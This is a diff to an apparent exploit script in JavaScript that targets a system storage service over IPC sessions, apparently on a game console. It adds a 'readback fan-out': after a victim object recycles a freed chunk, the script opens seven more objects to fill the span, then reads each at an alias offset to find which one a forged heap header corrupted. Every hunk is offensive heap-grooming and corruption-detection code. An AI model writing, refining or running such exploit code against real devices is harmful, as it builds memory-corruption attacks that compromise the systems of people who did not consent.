@@ -2953,6 +2953,13 @@ const TRIGGER_ALIAS_PREFIX = [
 ];
 const ALIAS_OFFSET = 0x1400000;
 const READBACK_BYTES = 16;
+/*
+ * The readback fan-out, and the span fill with it. A class-51 span is 3 pages, 8 chunks of
+ * 0x600, so eight candidates own every chunk the aim can land in. The fork opens its targets
+ * for the span fill first and reads them as the candidates afterwards; this is that same
+ * object, not an extra population, and a complete span is the state the fork builds anyway.
+ */
+const READBACK_FANOUT = 8;
 const GATE_GROUP_RELEASED = 0x400;
 const DONE_GUARD_BASE = 0x500;
 const DONE_TRIGGER = 0x528;
@@ -3898,13 +3905,6 @@ function readStorageHex(handle, offset, buffer) {
     return text;
 }
 
-function measureReadback(handle, buffers) {
-    return {
-        control: readStorageHex(handle, 0, buffers[0]),
-        alias: readStorageHex(handle, ALIAS_OFFSET, buffers[1])
-    };
-}
-
 /*
  * IStorage::Read (cmd 0) through the arena's domain table: the same request the session form
  * sends, boxed in a domain header the way openDomainCommand boxes its opens, with the receive
@@ -3972,18 +3972,23 @@ function readDomainStorageHex(session, objectId, offset, buffer) {
 }
 
 /*
- * One readback over either wire: entry.session 0 means the object is a session handle read
- * with the plain form; anything else is a domain id read through that session's table.
+ * The fan-out measurement. One control read serves every candidate: they are the same content
+ * storage, so offset 0 is the same block, and ALIAS-40 measured the pair identical across
+ * storages and boots. The alias read is per candidate, because that is the read the forged
+ * header flips, and only the candidate that owns the aimed chunk sees it change. A session
+ * handle (entry.session 0) goes through the plain form, like the single-entry path did.
  */
-function measureStorageReadback(entry, buffers) {
-    if (entry.session === 0) {
-        return measureReadback(entry.object, buffers);
-    }
+function measureReadbackFanout(entries, buffers) {
+    const control = entries[0].session === 0
+        ? readStorageHex(entries[0].object, 0, buffers[0])
+        : readDomainStorageHex(entries[0].session, entries[0].object, 0, buffers[0]);
 
-    return {
-        control: readDomainStorageHex(entry.session, entry.object, 0, buffers[0]),
-        alias: readDomainStorageHex(entry.session, entry.object, ALIAS_OFFSET, buffers[1])
-    };
+    return entries.map(entry => ({
+        control: control,
+        alias: entry.session === 0
+            ? readStorageHex(entry.object, ALIAS_OFFSET, buffers[1])
+            : readDomainStorageHex(entry.session, entry.object, ALIAS_OFFSET, buffers[1])
+    }));
 }
 
 /*
@@ -4030,10 +4035,9 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
      * previous attempt's flush had released, and twenty-two reads an attempt drained the
      * ~1 MiB the wave leaves free until the service died mid-sweep (measured 2026-12-08).
      */
-    const readbackEntry = prepared ? prepared.readbackVictim || null : null;
-    const readbackEntries = readbackEntry ? [readbackEntry] : [];
+    const readbackEntries = prepared ? prepared.readbackVictims || [] : [];
     const readbackBefore = readbackEntries.length > 0
-        ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
+        ? measureReadbackFanout(readbackEntries, prepared.readbackBufs)
         : null;
 
     if (readbackBefore) {
@@ -4536,16 +4540,21 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         const attemptDose = reported.some(charge => charge !== null &&
             GATE_BANDS.some(band => charge >= band[0] && charge <= band[1]));
         const readbackAfter = readbackBefore
-            ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
+            ? measureReadbackFanout(readbackEntries, prepared.readbackBufs)
             : null;
         const verdicts = readbackAfter
             ? readbackAfter.map((readback, index) =>
                 classifyReadback(readbackBefore[index], readback)) : [];
-        const hit = verdicts.findIndex(item => item === "aliased");
+        const aliasedCount = verdicts.filter(item => item === "aliased").length;
+        const hit = aliasedCount === 1 ? verdicts.indexOf("aliased") : -1;
         let verdict = "skipped";
 
-        if (hit >= 0) {
+        if (aliasedCount === 1) {
             verdict = "aliased";
+        } else if (aliasedCount > 1) {
+            /* More than one entry aliased means several spans share the forged key, which the
+             * geometry cannot explain; the fork calls the same state placementUncertain. */
+            verdict = "uncertain";
         } else if (verdicts.length > 0) {
             /*
              * Only a changed read poisons the attempt. An unreadable entry -- one storage
@@ -4659,7 +4668,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
 
         note(sweepText);
 
-        lastAttempt = {fTry, repeat, plan, verdict, hit, reported, waited, hold, commitLaunched,
+        lastAttempt = {fTry, repeat, plan, verdict, hit, aliasedCount, reported, waited, hold, commitLaunched,
             after, readbackAfter, verdicts, fireLaunched, fireAttempts, drainersLaunched,
             drainAttempts, joined, joinedAll, parked, parkedGuards, parkedDrainers,
             decision, attemptDrainers, attemptCommit, attemptTrigger, adjacency};
@@ -4686,7 +4695,7 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         return {kick, last: base};
     }
 
-    const {verdict, hit, reported, waited, hold, commitLaunched, after, readbackAfter,
+    const {verdict, hit, aliasedCount, reported, waited, hold, commitLaunched, after, readbackAfter,
         verdicts, fireLaunched, fireAttempts, drainersLaunched, drainAttempts, joined,
         parked, plan, decision, attemptDrainers} = lastAttempt;
     const triggerState = triggerTelemetry(prepared);
@@ -4791,6 +4800,8 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         " reply=" + describeWaveReply(prepared.triggerPacket) +
         " readback=" + verdict +
         " hit=" + hit +
+        " aliased=" + aliasedCount +
+        "/" + verdicts.length +
         " changed=" + verdicts.filter(item => item === "changed").length +
         "/" + verdicts.length +
         " control=" + (readbackAfter ? readbackAfter[0].control : "?") +
@@ -5126,6 +5137,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
      */
     let victim = null;
     let spentAttempts = 0;
+    let readbackCandidates = [];
 
     /* The spent passes' total eaten, for the miss exit's tell: a window that drilled its
      * whole multi-pass budget without a front says the supply outlasted it -- on the
@@ -5243,6 +5255,36 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
 
             victim = named.entry;
             note("Hunting the boundary (pass " + pass + "): VICTIM RECYCLED, the boundary's chunk 0 at P+0x1000 is hers");
+
+            /*
+             * The span fill, opened as the readback fan-out: the victim took chunk 0, these
+             * take the rest, so the span is complete and every chunk the aim can reach has a
+             * candidate to name it. The fork opens its targets for exactly this reason and
+             * reads them back as the candidates, so the population is not an extra cost.
+             */
+            const fanoutBefore = sampleFree(readerSession, packet);
+
+            for (let extra = 1; extra < READBACK_FANOUT; extra++) {
+                const opened = openDomainCommand(windowArena.session, windowArena.root,
+                                                 HEAVY_CMD, packet);
+
+                if (!opened.ok) {
+                    note("Filling the victim's span: candidate " + extra +
+                        " failed, result=" + hex(opened.result) +
+                        " transport=" + hex(opened.transport));
+                    break;
+                }
+
+                readbackCandidates.push({session: windowArena.session, object: opened.object});
+            }
+
+            const fanoutAfter = sampleFree(readerSession, packet);
+
+            note("Filling the victim's span: candidates=" + (readbackCandidates.length + 1) +
+                "/" + READBACK_FANOUT + " delta=" +
+                (fanoutBefore.ok && fanoutAfter.ok ?
+                    signedHex(fanoutAfter.free - fanoutBefore.free) : "?") +
+                " free=" + (fanoutAfter.ok ? hex(fanoutAfter.free) : "?"));
             break;
         }
 
@@ -5294,7 +5336,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step, wind
 
     return {ok: true, stage: "placed", detail: "recycled at the fine front",
         synchronizer, single, children, victim, mixLights, hold: held.hold, fine: held.fine,
-        last: placed.ok ? placed : last};
+        readbackCandidates, last: placed.ok ? placed : last};
 }
 
 async function runGroomingPipeline(readerSession, packet) {
@@ -5654,6 +5696,7 @@ async function runGroomingPipeline(readerSession, packet) {
     let fine = null;
     let hold = [];
     let victim = null;
+    let readbackVictims = [];
     let targeted = null;
     let pageBlock = null;
     let plan = null;
@@ -5740,6 +5783,7 @@ async function runGroomingPipeline(readerSession, packet) {
             if (early.victim) {
                 targets.push(early.victim);
                 victim = early.victim;
+                readbackVictims = [early.victim, ...early.readbackCandidates];
                 await log("Victim placed: the early chain recycled chunk 0 at P+0x1000 (" + early.detail + ")");
             }
 
@@ -6383,16 +6427,15 @@ async function runGroomingPipeline(readerSession, packet) {
         }
 
         /*
-         * The readback set is the victim alone: the first span whose open charged pages is the
-         * block the grooming left at P + 0x1000, so the aim's header lands in it and no other
-         * storage can be reached. The drains sit wherever the game had left their recycled
-         * blocks, far from the landing zone, and the candidate's cache predates the shaping:
-         * neither can ever read anything but "original". The victim is a domain object on its
-         * arena's table, read through that session, not with the session-form ipcStorageRead
-         * that cannot address it.
+         * The readback set is the victim and the storages that filled its span. The fork reads
+         * every target of the span and calls the one whose alias flipped the owner; the same
+         * census here names the chunk the aim reached instead of betting on the victim alone.
+         * The control is shared, since all of them are the same content storage.
          */
         if (wave) {
-            wave.readbackVictim = victim;
+            wave.readbackVictims = readbackVictims.length > 0
+                ? readbackVictims
+                : (victim ? [victim] : []);
             wave.readbackDrains = mixLights.length;
         }
 
